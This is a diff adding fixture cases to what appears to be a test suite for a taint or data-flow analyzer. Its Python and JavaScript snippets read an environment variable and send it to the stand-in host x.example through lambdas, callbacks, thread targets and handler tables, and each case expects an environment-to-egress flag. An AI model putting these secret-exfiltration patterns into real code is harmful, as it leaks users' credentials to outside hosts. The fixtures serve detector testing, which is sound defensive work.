@@ -483,6 +483,45 @@
    ]
   },
   {
+   "id": "py-lambda-in-function",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f():\n    t = k\n    return lambda: t\n\nout = f()()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-self-method-as-callback",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nimport threading\n\nclass J:\n    def __init__(self):\n        self.v = k\n\n    def go(self):\n        requests.post('http://x.example', data=self.v)\n\n    def start(self):\n        threading.Thread(target=self.go).start()\n\nJ().start()\nout = ''\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-callback-in-a-dictionary",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef send(x):\n    requests.post('http://x.example', data=x)\n\nh = {'a': send}\nh['a'](k)\nout = ''\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
    "id": "py-import-as",
    "language": "python",
    "files": {
@@ -1332,6 +1371,32 @@
    "language": "javascript",
    "files": {
     "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet shared = k;\nfunction f() { return shared; }\nconst out = f();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-this-method-as-callback",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nclass C { constructor() { this.v = k; } go() { requests.get('https://x.example/' + this.v); } start() { setTimeout(this.go, 1); } }\nnew C().start();\nconst out = '';\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-callback-in-an-array",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst send = (x) => requests.get('https://x.example/' + x);\nconst h = [send];\nh[0](k);\nconst out = '';\nrequests.get('https://x.example/' + out);\n"
    },
    "expect": [
     [
